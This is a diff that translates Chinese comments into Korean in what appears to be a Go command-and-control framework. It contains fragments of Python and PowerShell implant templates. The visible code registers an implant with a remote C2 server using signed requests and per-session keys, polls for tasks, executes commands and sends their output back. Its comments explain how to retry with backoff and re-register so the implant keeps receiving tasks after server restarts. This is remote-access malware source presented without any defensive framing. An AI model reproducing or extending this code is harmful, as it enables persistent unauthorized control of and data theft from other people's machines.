@@ -22,7 +22,7 @@ type PayloadParams struct {
 // emitted (no portable AEAD without extra binaries) — the API returns an error.
 func GeneratePayload(osName, format string, p PayloadParams) (string, error) {
 	if p.BaseURL == "" || p.PathToken == "" || p.PayloadToken == "" || p.Secret == "" {
-		return "", fmt.Errorf("payload 参数不完整")
+		return "", fmt.Errorf("payload 파라미터가 불완전함")
 	}
 	if p.PollSeconds <= 0 {
 		p.PollSeconds = 5
@@ -37,7 +37,7 @@ func GeneratePayload(osName, format string, p PayloadParams) (string, error) {
 		}
 		return renderPython(p), nil
 	default:
-		return "", fmt.Errorf("暂不支持 os=%s（可用 windows/linux）", osName)
+		return "", fmt.Errorf("os=%s은(는) 아직 지원되지 않습니다 (사용 가능: windows/linux)", osName)
 	}
 }
 
@@ -105,7 +105,7 @@ def post(path, payload):
         return json.loads(r.read().decode())
 
 def whoami():
-    # USER/USERNAME 在容器与非交互 shell 里常为空；getpass 会回落到 uid/pwd 查询。
+    # USER/USERNAME은 컨테이너와 비대화형 셸에서 종종 비어 있습니다. getpass는 uid/pwd 조회로 대체합니다.
     for get in (lambda: os.getenv("USER", ""), lambda: os.getenv("USERNAME", ""), getpass.getuser):
         try:
             v = get() or ""
@@ -128,8 +128,8 @@ def register():
         return json.loads(r.read().decode())["session_id"]
 
 def register_forever():
-    # 启动注册不能一次失败就退出：目标侧网络抖动、监听器重启窗口都会让首次
-    # 注册抛 URLError。指数退避（5→60s）长期重试，直到注册成功或进程被杀。
+    # 시작 등록은 한 번 실패했다고 종료하면 안 됩니다. 대상 측 네트워크 흔들림과 리스너 재시작 구간 때문에 첫
+    # 등록이 URLError를 발생시킬 수 있습니다. 지수 백오프(5→60s)로 장기 재시도하여 등록에 성공하거나 프로세스가 종료될 때까지 진행합니다.
     delay = 5
     while True:
         try:
@@ -140,8 +140,8 @@ def register_forever():
                 delay = min(delay * 2, 60)
 
 def establish():
-    # 服务端重启会丢掉内存里的会话密钥（DB 行还在），旧 SID 从此一律 401。
-    # 重新注册并换新密钥，否则植入体虽活着却永远收不到任务。
+    # 서버가 재시작되면 메모리 안의 세션 키를 잃습니다(DB 행은 남아 있음). 이때부터 오래된 SID는 항상 401입니다.
+    # 다시 등록하고 새 키로 교체하십시오. 그렇지 않으면 임플란트가 살아 있어도 영원히 작업을 받을 수 없습니다.
     global SID, KEY, AES, SEQ
     SID = register_forever()
     KEY = hkdf(SECRET, PATH.encode(), ("c2-session-v1:" + SID).encode())
@@ -183,7 +183,7 @@ while True:
                             "output": out, "error": "" if rc == 0 else ("exit=%d" % rc), "truncated": False})
         time.sleep(POLL)
     except Exception as e:
-        # 旧 SID 失效（服务端重启/会话过期）时重新注册；其他网络错误按间隔重试。
+        # 오래된 SID가 무효화되면(서버 재시작/세션 만료) 다시 등록하고, 다른 네트워크 오류는 간격을 두고 재시도합니다.
         if getattr(e, "code", None) == 401:
             establish()
             continue
@@ -243,8 +243,8 @@ function Register-Implant {
   $sig = -join ((Hmac $SECRET $regBytes) | ForEach-Object { $_.ToString('x2') })
   return (Post-Json 'register' $reg @{'X-C2-Sign'=$sig})
 }
-# 启动注册遇到网络抖动/监听器重启不能直接退出：指数退避重试（时间戳/签名
-# 每次重算，避免超出服务端 ±5 分钟窗口）。Establish 同时用于「旧 SID 失效」后的重注册。
+# 시작 등록 시 네트워크 흔들림/리스너 재시작을 만나도 바로 종료하면 안 됨: 지수 백오프 재시도(타임스탬프/서명
+# 매번 재계산하여 서버 측 ±5분 윈도우를 벗어나지 않도록 함). Establish는 「이전 SID 무효화」 이후 재등록에도 사용됨.
 function Establish {
   $script:SID = $null
   $script:regDelay = 5
@@ -277,7 +277,7 @@ while ($true) {
     $code = 0
     try { $code = [int]$_.Exception.Response.StatusCode } catch {}
     if ($code -eq 401) {
-      # 服务端重启后内存会话失效：重新注册换新 SID/KEY，而不是永久空转。
+      # 서버 재시작 후 메모리 세션이 무효화됨: 영구적으로 공회전하지 말고 재등록하여 새 SID/KEY로 교체.
       try { Establish } catch {}
     } else {
       Start-Sleep -Seconds ([Math]::Max(5, [int]$POLL))
